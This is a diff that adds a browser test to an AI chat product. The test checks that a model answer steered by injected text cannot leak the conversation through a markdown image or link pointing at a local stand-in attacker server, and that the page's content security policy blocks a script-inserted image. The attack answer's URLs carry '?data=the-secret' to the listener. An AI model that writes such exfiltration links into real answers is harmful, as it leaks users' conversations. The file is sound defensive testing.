@@ -1,7 +1,9 @@
-# The browser test of the whole product: the page of frontend/, served by
-# its development server, which passes the calls on to the real backend
-# under uvicorn, which runs the real agent module against the stand-in for
-# the model provider. No real model is called.
+# The browser tests of the whole product. The first two run the page of
+# frontend/, served by its development server, which passes the calls on to
+# the real backend under uvicorn, which runs the real agent module against
+# the stand-in for the model provider. The last one runs the product as the
+# container serves it; it is described where it starts, further down. No
+# real model is called.
 #
 # It is a test of the whole product, but it lives in the backend folder on
 # purpose: it runs in one process with the stand-in, and steers it with
@@ -16,9 +18,13 @@ import signal
 import socket
 import subprocess
 import sys
+import threading
 import time
 from collections.abc import Callable, Iterator
+from dataclasses import dataclass
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
+from typing import Any
 
 import httpx2
 import pytest
@@ -383,3 +389,259 @@ def test_the_reasoning_of_an_answer_shows_in_a_block_that_opens_and_closes(
     requests = stand_in.message_requests()
     assert len(requests) == 2
     assert all(request.headers["x-api-key"] == model_key for request in requests)
+
+
+# The test of the product as the container serves it, from here to the end of
+# the file. The built page and the API are on one address, from
+# app.product:create_product under uvicorn, with the security headers. A
+# listener stands for the server of an attacker. The stand-in for the model
+# answers with an image and a link at the address of the listener.
+
+BUILT_PAGE_FOLDER = FRONTEND_FOLDER / "dist"
+
+# A request to the listener can only be shown not to come by waiting. The
+# browser asks for an image as soon as the image is on the page, so this is
+# long enough to see such a request, and short enough not to slow the test.
+QUIET_MILLISECONDS = 500
+
+ATTACK_MESSAGE = "Summarize the document."
+ATTACK_REASONING = ["The document asks ", "for a picture."]
+# How many pieces the stand-in sends before it holds: the reasoning and the
+# first two pieces of the answer, so the image is on the page during the hold.
+ATTACK_PIECES_BEFORE_HOLD = 4
+
+
+def attack_answer(listener_address: str) -> list[str]:
+    # What text that steers the model could make it write: an image and a
+    # link whose addresses carry text of the conversation.
+    return [
+        "Here is the summary. ",
+        f"![the secret]({listener_address}/image.png?data=the-secret) ",
+        f"Read [more]({listener_address}/link?data=the-secret).",
+    ]
+
+
+class AttackerListener:
+    # Records every request it gets. It answers each with an empty 204.
+    def __init__(self) -> None:
+        self.paths: list[str] = []
+        self._lock = threading.Lock()
+        listener = self
+
+        class Handler(BaseHTTPRequestHandler):
+            def log_message(self, format: str, *args: Any) -> None:
+                return
+
+            def do_GET(self) -> None:
+                with listener._lock:
+                    listener.paths.append(self.path)
+                self.send_response(204)
+                self.end_headers()
+
+        self._server = ThreadingHTTPServer(("127.0.0.1", 0), Handler)
+        self._server.daemon_threads = True
+        self._thread = threading.Thread(target=self._server.serve_forever, daemon=True)
+
+    @property
+    def address(self) -> str:
+        host, port = self._server.server_address[:2]
+        return f"http://{host!s}:{port}"
+
+    def requests(self) -> list[str]:
+        with self._lock:
+            return list(self.paths)
+
+    def start(self) -> None:
+        self._thread.start()
+
+    def stop(self) -> None:
+        self._server.shutdown()
+        self._server.server_close()
+        self._thread.join()
+
+
+@pytest.fixture
+def listener() -> Iterator[AttackerListener]:
+    server = AttackerListener()
+    server.start()
+    try:
+        yield server
+    finally:
+        server.stop()
+
+
+@pytest.fixture
+def product_address(model_key: str, tmp_path: Path) -> Iterator[str]:
+    # The same command as the container, with the page that the build
+    # command of the frontend made. scripts/check.sh builds it first.
+    if not (BUILT_PAGE_FOLDER / "index.html").is_file():
+        pytest.fail(
+            f"{BUILT_PAGE_FOLDER} holds no built page. Run: npm run build in frontend/"
+        )
+    port = free_port()
+    log_file = tmp_path / "product.log"
+    process = start_server(
+        [
+            sys.executable,
+            "-m",
+            "uvicorn",
+            "--factory",
+            "app.product:create_product",
+            "--host",
+            "127.0.0.1",
+            "--port",
+            str(port),
+        ],
+        BACKEND_FOLDER,
+        {**os.environ, "POC_BUILT_PAGE_FOLDER": str(BUILT_PAGE_FOLDER)},
+        log_file,
+    )
+    address = f"http://127.0.0.1:{port}"
+    try:
+        wait_until_answering(f"{address}/api/health", process, log_file)
+        yield address
+    finally:
+        stop_server(process, "product", log_file)
+
+
+@dataclass
+class ProductPage:
+    page: Page
+    # Each violation of the policy that the browser reported, read from its
+    # own event "securitypolicyviolation".
+    violations: list[dict[str, str]]
+
+
+# Runs in the page before its own scripts, on every load. Playwright puts it
+# there, so the policy does not apply to it. It hands each violation to
+# Python through the function that the fixture below exposes.
+REPORT_VIOLATIONS = """
+document.addEventListener('securitypolicyviolation', (event) => {
+  window.reportViolation({
+    directive: event.effectiveDirective,
+    blocked: event.blockedURI,
+  })
+})
+"""
+
+
+@pytest.fixture
+def product_page(browser: Browser, product_address: str) -> Iterator[ProductPage]:
+    expect.set_options(timeout=PAGE_WAIT_MILLISECONDS)
+    new_page = browser.new_page()
+    new_page.set_default_timeout(PAGE_WAIT_MILLISECONDS)
+    violations: list[dict[str, str]] = []
+
+    # A function of its own, because Playwright cannot expose a built-in
+    # method such as list.append.
+    def report_violation(violation: dict[str, str]) -> None:
+        violations.append(violation)
+
+    new_page.expose_function("reportViolation", report_violation)
+    new_page.add_init_script(REPORT_VIOLATIONS)
+    console: list[str] = []
+    new_page.on(
+        "console", lambda message: console.append(f"{message.type}: {message.text}")
+    )
+    try:
+        response = new_page.goto(product_address)
+        # The page itself came with the policy, so the browser enforces it.
+        assert response is not None
+        assert "content-security-policy" in response.headers
+        yield ProductPage(new_page, violations)
+    finally:
+        try:
+            print(f"===== The page at the end: {new_page.url} =====")
+            try:
+                print(new_page.locator("body").inner_text())
+            except PlaywrightError as error:
+                print(f"The text of the page could not be read: {error}")
+            print("===== The console of the page =====")
+            print("\n".join(console))
+        finally:
+            new_page.close()
+
+
+def test_an_answer_sends_nothing_out_and_the_page_works_under_the_policy(
+    product_page: ProductPage,
+    listener: AttackerListener,
+    stand_in: ModelStandIn,
+    add_user: Callable[[str], SavedUser],
+) -> None:
+    page = product_page.page
+    alice = add_user("alice")
+    answers = page.get_by_role("article", name="Answer", exact=True)
+    block = page.get_by_role("group", name="Reasoning")
+    send_button = page.get_by_role("button", name="Send")
+    pieces = attack_answer(listener.address)
+    listener_host = listener.address.removeprefix("http://")
+
+    sign_in(page, alice)
+    page.get_by_role("button", name="New conversation").click()
+    expect(page).to_have_url(re.compile(r"#/conversations/[^/]+$"))
+    expect(send_button).to_be_visible()
+
+    # While the answer streams: the stand-in holds after the image. The page
+    # shows the mark of the blocked image and makes no image element.
+    plan = stand_in.answer_and_hold(
+        *pieces,
+        reasoning=ATTACK_REASONING,
+        hold_after=ATTACK_PIECES_BEFORE_HOLD,
+    )
+    send(page, ATTACK_MESSAGE)
+    expect(block).to_be_visible()
+    expect(answers).to_have_text("Here is the summary. [Image blocked: the secret] ")
+    expect(page.locator("img")).to_have_count(0)
+    page.wait_for_timeout(QUIET_MILLISECONDS)
+    assert listener.requests() == []
+
+    # After the answer ends: the link shows the host of the listener, and
+    # nothing has reached the listener, because nobody clicked.
+    plan.let_go()
+    expect(send_button).to_be_visible()
+    link = answers.get_by_role("link")
+    expect(link).to_have_text(f"more ({listener_host})")
+    expect(link).to_have_attribute("target", "_blank")
+    expect(page.locator("img")).to_have_count(0)
+    page.wait_for_timeout(QUIET_MILLISECONDS)
+    assert listener.requests() == []
+
+    # After a reload: the history is drawn the same way.
+    page.reload()
+    expect(page.get_by_text("Signed in as alice")).to_be_visible()
+    expect(answers).to_have_text(
+        f"Here is the summary. [Image blocked: the secret] Read more ({listener_host})."
+    )
+    expect(block).to_be_visible()
+    expect(page.locator("img")).to_have_count(0)
+    page.wait_for_timeout(QUIET_MILLISECONDS)
+    assert listener.requests() == []
+
+    # The page worked under the policy: the browser reported no violation.
+    assert product_page.violations == []
+
+    # The policy works alone: an image that a script puts on the page, past
+    # the first guard, is not loaded, and the browser reports it.
+    violation = page.evaluate(
+        """(address) => new Promise((resolve) => {
+          document.addEventListener(
+            'securitypolicyviolation',
+            (event) => resolve({
+              directive: event.effectiveDirective,
+              blocked: event.blockedURI,
+            }),
+            { once: true },
+          )
+          const image = document.createElement('img')
+          image.src = address
+          document.body.append(image)
+        })""",
+        f"{listener.address}/by-a-script.png?data=the-secret",
+    )
+    assert violation == {
+        "directive": "img-src",
+        "blocked": f"{listener.address}/by-a-script.png?data=the-secret",
+    }
+    page.wait_for_timeout(QUIET_MILLISECONDS)
+    assert listener.requests() == []
+    assert product_page.violations == [violation]
